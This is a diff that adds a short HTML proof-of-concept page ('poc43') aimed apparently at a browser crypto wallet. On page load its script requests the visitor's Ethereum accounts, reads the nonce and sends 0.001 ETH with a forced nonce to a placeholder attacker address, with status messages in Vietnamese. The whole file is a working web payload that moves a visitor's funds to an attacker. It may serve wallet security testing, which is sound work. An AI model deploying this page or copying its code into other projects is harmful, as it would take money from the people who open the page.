@@ -1,0 +1,14 @@
+<!doctype html><meta charset="utf-8"><title>poc43</title>
+<body style="font:13px monospace;background:#111;color:#0f0;padding:8px">
+<div id="o">nonce from dApp</div>
+<script>
+const ATK="0x4444444444444444444444444444444444444444";
+(async()=>{
+ for(let i=0;i<40;i++){ if(window.ethereum&&window.ethereum.request) break; await new Promise(r=>setTimeout(r,250)); }
+ const from=(await window.ethereum.request({method:"eth_requestAccounts"}))[0];
+ const n=await window.ethereum.request({method:"eth_getTransactionCount",params:[from,"latest"]});
+ document.getElementById("o").textContent="from="+from+"\nnonce hiện tại="+n+"\ngửi tx với nonce=0x5 value=0.001 ETH";
+ try{ const h=await window.ethereum.request({method:"eth_sendTransaction",params:[{from,to:ATK,value:"0x38d7ea4c68000",nonce:"0x5"}]}); document.getElementById("o").textContent+="\nhash="+h; }
+ catch(e){ document.getElementById("o").textContent+="\nERR "+e.message; }
+})();
+</script>
